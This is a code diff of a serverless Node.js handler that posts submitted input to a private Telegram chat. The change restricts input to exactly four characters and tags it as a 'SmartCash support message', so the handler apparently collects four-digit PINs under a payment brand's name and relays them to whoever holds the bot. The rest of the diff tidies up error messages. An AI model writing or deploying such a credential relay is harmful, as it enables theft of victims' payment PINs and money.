@@ -1,4 +1,6 @@
+
 module.exports = async (req, res) => {
+
   if (req.method !== "POST") {
     return res.status(405).json({
       success: false,
@@ -7,15 +9,15 @@ module.exports = async (req, res) => {
   }
 
   try {
-    const { text, form } = req.body || {};
+    const { message } = req.body || {};
 
     if (
-      typeof text !== "string" ||
-      !text.trim()
+      typeof message !== "string" ||
+      Array.from(message).length !== 4
     ) {
       return res.status(400).json({
         success: false,
-        error: "Message is required"
+        error: "Exactly four characters are required."
       });
     }
 
@@ -23,7 +25,7 @@ module.exports = async (req, res) => {
     const chatId = process.env.TELEGRAM_CHAT_ID;
 
     if (!token || !chatId) {
-      throw new Error("Telegram environment variables missing");
+      throw new Error("Telegram configuration is missing.");
     }
 
     const telegramResponse = await fetch(
@@ -35,10 +37,7 @@ module.exports = async (req, res) => {
         },
         body: JSON.stringify({
           chat_id: chatId,
-          text:
-            `NEW WEBSITE SUBMISSION\n\n` +
-            `Form: ${form || "Website form"}\n\n` +
-            `${text}`
+          text: `SmartCash support message: ${message}`
         })
       }
     );
@@ -46,25 +45,22 @@ module.exports = async (req, res) => {
     const result = await telegramResponse.json();
 
     if (!telegramResponse.ok || !result.ok) {
-      console.error("Telegram error:", result);
-
-      return res.status(502).json({
-        success: false,
-        error: "Telegram delivery failed"
-      });
+      throw new Error("Telegram delivery failed.");
     }
 
     return res.status(200).json({
       success: true,
-      message: "Notification delivered"
+      message: "Message delivered."
     });
 
   } catch (error) {
-    console.error("API error:", error);
+
+    console.error("Notification error:", error);
 
     return res.status(500).json({
       success: false,
-      error: "Server notification failed"
+      error: "Unable to send message."
     });
+
   }
 };
